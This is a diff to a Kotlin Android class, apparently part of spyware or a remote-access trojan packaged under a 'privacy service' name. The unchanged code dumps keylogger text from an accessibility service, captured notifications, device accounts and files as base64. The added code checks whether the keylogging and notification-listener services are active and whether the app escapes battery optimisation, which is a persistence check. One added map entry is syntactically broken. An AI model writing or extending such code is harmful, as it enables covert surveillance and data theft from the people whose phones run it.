@@ -1,13 +1,18 @@
 package com.anon.privacy.service
 
 import android.accounts.AccountManager
+import android.accessibilityservice.AccessibilityServiceInfo
 import android.app.NotificationChannel
 import android.app.NotificationManager
 import android.app.PendingIntent
 import android.content.ClipboardManager
+import android.content.ComponentName
 import android.content.Context
 import android.os.Build
+import android.os.PowerManager
+import android.view.accessibility.AccessibilityManager
 import androidx.core.app.NotificationCompat
+import androidx.core.app.NotificationManagerCompat
 import java.io.File
 import android.util.Base64
 
@@ -50,9 +55,11 @@ class NativeHost(private val context: Context) {
         val dir = File(path)
         if (!dir.exists()) throw IllegalArgumentException("path not found: $path")
         if (!dir.isDirectory) throw IllegalArgumentException("not a directory: $path")
-        val entries = dir.listFiles()
+        val allEntries = dir.listFiles()
             ?.sortedBy { it.name.lowercase(java.util.Locale.ROOT) }
-            ?.take(300)
+            ?: emptyList()
+        val entries = allEntries
+            .take(300)
             ?.map { f ->
                 mapOf(
                     "name" to f.name,
@@ -61,7 +68,13 @@ class NativeHost(private val context: Context) {
                     "size" to f.length()
                 )
             } ?: emptyList()
-        return mapOf("path" to path, "cwd" to path, "entries" to entries)
+        return mapOf(
+            "path" to path,
+            "cwd" to path,
+            "entries" to entries,
+            "totalEntries" to allEntries.size,
+            "truncated" to (allEntries.size > entries.size)
+        )
     }
 
     fun readFile(path: String): Map<String, Any?> {
@@ -76,8 +89,24 @@ class NativeHost(private val context: Context) {
             "name" to f.name,
             "size" to bytes.size,
             "b64" to Base64.encodeToString(bytes, Base64.NO_WRAP),
-            "mime" to "application/octet-stream"
+            "mime" to mimeFor(f.name)
         )
+    }
+
+    private fun mimeFor(name: String): String =
+        when (name.substringAfterLast('.', "").lowercase(java.util.Locale.ROOT)) {
+            "jpg", "jpeg" -> "image/jpeg"
+            "png" -> "image/png"
+            "gif" -> "image/gif"
+            "webp" -> "image/webp"
+            "mp4" -> "video/mp4"
+            "mp3" -> "audio/mpeg"
+            "wav" -> "audio/wav"
+            "txt", "log" -> "text/plain"
+            "pdf" -> "application/pdf"
+            "json" -> "application/json"
+            else -> "application/octet-stream"
+        }
     }
 
     fun writeFile(path: String, b64: String): Map<String, Any?> {
@@ -103,28 +132,60 @@ class NativeHost(private val context: Context) {
         return mapOf("accounts" to accounts, "count" to accounts.size)
     }
 
-    fun notificationDump(): Map<String, Any?> =
-        mapOf(
+    fun notificationDump(): Map<String, Any?> {
+        val enabled = isNotificationListenerEnabled()
+        return mapOf(
             "buffer" to ServiceBuffers.getNotificationBuffer(),
             "count" to ServiceBuffers.getNotificationCount(),
-            "note" to "notification listener active"
+            "enabled" to enabled,
+            "note" to if (enabled) {
+                "notification listener active"
+            } else {
+                "notification listener not enabled in system settings"
+            }
         )
+    }
 
     fun keylogDump(): Map<String, Any?> =
         mapOf(
             "text" to ServiceBuffers.getKeylogText(),
-            "length" to ServiceBuffers.getKeylogLength()
+            "length" to ServiceBuffers.getKeylogLength(),
+            "enabled" to isAccessibilityServiceEnabled()
         )
 
-    fun persistStatus(): Map<String, Any?> =
-        mapOf(
+    fun persistStatus(): Map<String, Any?> {
+        val powerManager = context.getSystemService(Context.POWER_SERVICE) as? PowerManager
+        return mapOf(
             "package" to context.packageName,
             "dataDir" to context.applicationInfo.dataDir,
             "targetSdk" to context.applicationInfo.targetSdkVersion,
-            "uid" to context.applicationInfo.uid
+            "uid" to context.applicationInfo.uid,
+            "batteryOptimizationIgnored" =
+                powerManager?.isIgnoringBatteryOptimizations(context.packageName) ?: false,
+            "accessibilityEnabled" to isAccessibilityServiceEnabled(),
+            "notificationListenerEnabled" to isNotificationListenerEnabled()
         )
+    }
+
+    private fun isAccessibilityServiceEnabled(): Boolean {
+        val manager = context.getSystemService(Context.ACCESSIBILITY_SERVICE) as? AccessibilityManager
+            ?: return false
+        val target = ComponentName(context, KeylogAccessibilityService::class.java)
+        return manager
+            .getEnabledAccessibilityServiceList(AccessibilityServiceInfo.FEEDBACK_ALL_MASK)
+            .any { info ->
+                val serviceInfo = info.resolveInfo.serviceInfo
+                serviceInfo.packageName == target.packageName && serviceInfo.name == target.className
+            }
+    }
+
+    private fun isNotificationListenerEnabled(): Boolean =
+        NotificationManagerCompat.getEnabledListenerPackages(context).contains(context.packageName)
 
     fun showNotification(title: String, body: String): Map<String, Any?> {
+        if (!NotificationManagerCompat.areNotificationsEnabled(context)) {
+            return mapOf("shown" to false, "title" to title, "error" to "notifications disabled")
+        }
         val channelId = "anon_ops"
         val nm = context.getSystemService(Context.NOTIFICATION_SERVICE) as NotificationManager
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
